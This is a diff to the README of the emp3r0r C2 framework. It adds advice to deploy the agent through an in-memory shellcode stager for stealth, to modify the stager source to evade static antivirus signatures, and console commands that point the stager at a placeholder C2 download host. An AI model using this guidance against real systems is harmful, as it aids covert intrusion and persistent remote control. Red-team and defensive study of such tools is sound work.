@@ -11,6 +11,13 @@ It supports a variety of transport mechanisms for secure communication.
 - Cross-Platform: Supports Linux on all CPU architectures, Windows (386/amd64).
 - Flexible Configuration: Customizable installation paths, agent generation, and communication methods.
 
+> [!TIP]
+> **Explore More**:
+> - [Customizable Transport](Customizable-Transport.md): Detail your C2 paths and traffic shaping.
+> - [Modules](Modules.md): Learn about the extensible module system and Linux BOF support.
+> - [Linux Stager](Linux-Stager.md): Detailed guide on standard and shellcode stagers.
+> - [Terminal UI](Terminal-UI.md): Master the emp3r0r console.
+
 ---
 
 ## Installation
@@ -118,6 +125,22 @@ generate --type linux_executable --arch amd64 \
 - Combine with `--proxy`, `--cdn`, or `--kcp` as needed. See `generate -h` for all flags.
 
 The agent binary is saved under `~/.emp3r0r` (workspace default).
+
+### 3. Recommended Execution: Shellcode Stager
+
+On Linux targets, use the **`shellcode_stager`** for the best stealth. It loads the agent entirely in memory, avoiding disk artifacts.
+
+**Key Advice**: Users are strongly advised to **modify the stager source code** (located in `core/modules/stager/` and `core/modules/shellcode_stager/`) before compilation to customize behavior and evade static signatures.
+
+```bash
+# From the emp3r0r console
+use shellcode_stager
+set DOWNLOAD_HOST your.c2.ip
+set DOWNLOAD_PORT 8080
+run
+```
+
+See the [Linux Stager](Linux-Stager.md) page for detailed instructions on using and customizing stagers.
 
 ---
 
@@ -249,17 +272,7 @@ Agents can communicate and form a proxy chain using UDP broadcasting. This allow
 
 Agents can use DNS over HTTPS to securely resolve domain names for C2 connections.
 
----
 
-## Command-Line Options and Environment Variables
-
-- `VERBOSE=true`: Enable logging for agents.
-- `PERSISTENT=true`: Prevent agent from self-deleting.
-- `REPLACE_AGENT=true`: Replace existing agent process on the target.
-- `ELVSH=true`: Run the agent as an interactive `elvsh` shell.
-- `-version`: View agent version.
-
----
 
 ## Advanced Features
 
